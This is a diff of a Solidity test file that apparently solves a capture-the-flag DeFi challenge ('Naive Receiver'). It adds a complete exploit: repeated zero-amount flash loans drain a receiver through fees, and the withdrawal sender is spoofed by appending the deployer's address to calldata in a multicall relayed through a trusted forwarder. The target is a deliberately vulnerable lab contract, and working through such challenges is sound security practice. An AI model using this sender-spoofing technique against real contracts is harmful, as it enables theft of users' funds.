@@ -46,8 +46,8 @@ contract NaiveReceiverChallenge is Test {
 
         // Deploy flashloan receiver contract and fund it with some initial WETH
         receiver = new FlashLoanReceiver(address(pool));
-        weth.deposit{value: WETH_IN_RECEIVER}();
-        weth.transfer(address(receiver), WETH_IN_RECEIVER);
+        weth.deposit{value: WETH_IN_RECEIVER}(); // Deployer deposits ETH and receives WETH
+        weth.transfer(address(receiver), WETH_IN_RECEIVER); // Deployer funds the receiver
 
         vm.stopPrank();
     }
@@ -77,7 +77,43 @@ contract NaiveReceiverChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_naiveReceiver() public checkSolvedByPlayer {
-        
+        bytes[] memory callDatas = new bytes[](11);
+
+        // 1) Drain the receiver's 10 WETH: each flashLoan costs it the FIXED_FEE (1 WETH),
+        //    credited to deposits[feeReceiver]. amount = 0 so no principal needs to move,
+        //    only the fee — the receiver just needs to cover 10 x 1 WETH in fees.
+        for (uint256 i = 0; i < 10; i++) {
+            callDatas[i] = abi.encodeCall(NaiveReceiverPool.flashLoan, (receiver, address(weth), 0, bytes("")));
+        }
+
+        // 2) Spoof _msgSender() as the deployer (who is also feeReceiver here) to withdraw
+        //    everything in one shot. This sub-call's msg.data is data[10] itself, so we
+        //    control the trailing 20 bytes freely — no forwarder signature covers this.
+        callDatas[10] = abi.encodePacked(
+            abi.encodeCall(NaiveReceiverPool.withdraw, (WETH_IN_POOL + WETH_IN_RECEIVER, payable(recovery))), deployer
+        );
+
+        bytes memory multicallData = abi.encodeCall(Multicall.multicall, (callDatas));
+
+        // 3) Wrap the whole multicall in one signed forwarder request, signed as player
+        //    (valid — request.from == player, so the forwarder's own check passes).
+        BasicForwarder.Request memory request = BasicForwarder.Request({
+            from: player,
+            target: address(pool),
+            value: 0,
+            gas: 30_000_000,
+            nonce: forwarder.nonces(player),
+            data: multicallData,
+            deadline: block.timestamp + 1 days
+        });
+
+        bytes32 requestHash =
+            keccak256(abi.encodePacked("\x19\x01", forwarder.domainSeparator(), forwarder.getDataHash(request)));
+
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, requestHash);
+        bytes memory signature = abi.encodePacked(r, s, v);
+
+        forwarder.execute(request, signature);
     }
 
     /**
